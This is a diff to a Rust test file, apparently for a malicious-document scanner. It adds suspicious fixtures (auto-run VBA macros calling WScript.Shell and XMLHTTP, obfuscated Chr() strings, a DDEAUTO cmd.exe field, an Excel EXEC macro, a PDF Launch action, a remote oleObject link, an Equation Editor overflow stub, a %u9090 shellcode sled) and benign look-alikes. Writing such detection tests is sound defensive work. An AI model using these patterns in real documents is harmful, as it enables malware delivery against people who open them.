@@ -118,6 +118,32 @@ fn noise() -> Vec<u8> {
 }
 
 /// `(rule that must match, content)`
+/// Source of a macro, as it is once decompressed.
+fn macro_source(lines: &[&str]) -> Vec<u8> {
+    let start = "Attribute VB_Name = \"ThisDocument\"\r\n";
+    [start, &lines.join("\r\n")].concat().into_bytes()
+}
+
+/// An object of the old Equation Editor of Word, with the name of a font.
+fn equation(font: &[u8]) -> Vec<u8> {
+    let mut bytes = vec![0; 28];
+    bytes[..6].copy_from_slice(&[0x1C, 0, 0, 0, 2, 0]);
+    bytes.extend([3, 1, 1, 3, 10, 10, 1, 8, 90, 90]);
+    bytes.extend(font);
+    bytes.extend([0; 40]);
+    bytes
+}
+
+fn relation(kind: &str, target: &str) -> Vec<u8> {
+    let schema = "http://schemas.openxmlformats.org";
+    format!(
+        "<Relationships xmlns=\"{schema}/package/2006/relationships\"><Relationship Id=\"rId1\" \
+         Type=\"{schema}/officeDocument/2006/relationships/{kind}\" Target=\"{target}\" \
+         TargetMode=\"External\"/></Relationships>"
+    )
+    .into_bytes()
+}
+
 fn suspicious() -> Vec<(&'static str, Vec<u8>)> {
     let encoded = "QQBB".repeat(12);
     let write = ["Write", "ProcessMemory"].concat();
@@ -227,6 +253,50 @@ fn suspicious() -> Vec<(&'static str, Vec<u8>)> {
                 "https://example.test/a.hta",
             ),
         ),
+        (
+            "malyx_macro_runs_a_program",
+            macro_source(&[
+                "Sub AutoOpen()",
+                &["Set request = CreateObject(\"MSXML2.", "XMLHTTP\")"].concat(),
+                &["CreateObject(\"WScript", ".Shell\").Run file"].concat(),
+                "End Sub",
+            ]),
+        ),
+        (
+            "malyx_macro_hides_its_text",
+            macro_source(&[
+                "Private Sub Document_Open()",
+                &["text = ", &"Chr(99) & ".repeat(80)].concat(),
+                "CreateObject(text)",
+            ]),
+        ),
+        (
+            "malyx_excel_macro_runs_a_program",
+            b"<xm:macrosheet><c r=\"A1\"><f>EXEC(\"calc\")</f></c></xm:macrosheet>".to_vec(),
+        ),
+        (
+            "malyx_document_command_field",
+            [
+                &b"<w:instrText xml:space=\"preserve\"> DDE"[..],
+                b"AUTO c:\\\\windows\\\\cmd.exe \"/k calc\" </w:instrText>",
+            ]
+            .concat(),
+        ),
+        (
+            "malyx_document_loads_a_remote_program",
+            relation("oleObject", &["https://a.example/a.ht", "ml!"].concat()),
+        ),
+        ("malyx_equation_exploit", equation(&[b'A'; 48])),
+        (
+            "malyx_pdf_runs_a_program",
+            b"<< /S /Launch /Win << /F (cmd.exe) /P (/c calc) >> >>".to_vec(),
+        ),
+        (
+            "malyx_shellcode_in_script",
+            ["var code = une", "scape(\"", &"%u9090".repeat(30), "\");"]
+                .concat()
+                .into_bytes(),
+        ),
     ]
 }
 
@@ -308,6 +378,45 @@ fn harmless() -> Vec<(&'static str, Vec<u8>)> {
         (
             "the shortcut of a command prompt",
             shortcut(r"..\Windows\System32\cmd.exe", "/k cd C:\\project"),
+        ),
+        (
+            "a macro that starts by itself and calculates",
+            macro_source(&[
+                "Sub Workbook_Open()",
+                "' The command shell and powershell are not used here.",
+                "Range(\"A1\").Value = Chr(65) & \"b\"",
+                "End Sub",
+            ]),
+        ),
+        (
+            "a macro that opens a program when a button is used",
+            macro_source(&[
+                "Sub OpenCalculator()",
+                &["Shell", "(\"powershell -File report.ps1\")"].concat(),
+                "End Sub",
+            ]),
+        ),
+        (
+            "an ordinary sheet",
+            b"<worksheet><c r=\"A1\"><f>SUM(B1:B9)</f></c></worksheet>".to_vec(),
+        ),
+        (
+            "a link to a cell of another document",
+            b"<w:instrText> DDEAUTO Excel.Sheet.8 \"C:\\\\a.xls\" \"R1C1\" </w:instrText>".to_vec(),
+        ),
+        (
+            "a template of the company",
+            relation("attachedTemplate", "https://company.sharepoint.com/a.dotx"),
+        ),
+        ("an ordinary equation", equation(b"Times New Roman")),
+        (
+            "a PDF with a link and a form",
+            b"<< /S /URI /URI (https://example.com) >> << /S /JavaScript /JS (AFNumber_Format(2);) >>"
+                .to_vec(),
+        ),
+        (
+            "a script that decodes a word",
+            b"document.title = unescape(\"%u0061%u0062\");".to_vec(),
         ),
     ]
 }
